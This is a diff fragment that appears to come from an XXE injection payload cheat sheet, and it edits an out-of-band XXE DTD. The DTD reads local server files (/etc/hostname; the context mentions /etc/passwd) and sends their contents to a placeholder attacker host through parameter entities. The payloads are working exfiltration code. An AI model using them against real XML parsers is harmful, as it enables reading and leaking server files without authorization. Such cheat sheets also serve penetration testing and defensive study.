@@ -381,9 +381,10 @@ Send the content of `/etc/passwd` to `http://[ATTACKER.DOMAIN.TLD]`, you may rec
 <data>&send;</data>
 
 File stored on http://[ATTACKER.DOMAIN.TLD]/parameterEntity_oob.dtd
-<!ENTITY % file SYSTEM "file:///sys/power/image_size">
-<!ENTITY % all "<!ENTITY send SYSTEM 'http://[ATTACKER.DOMAIN.TLD]/?%file;'>">
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % all "<!ENTITY &#x25; send SYSTEM 'http://[attacker-server]/?%file;'>">
 %all;
+%send;
 ```
 
 ### XXE OOB with DTD and PHP Filter
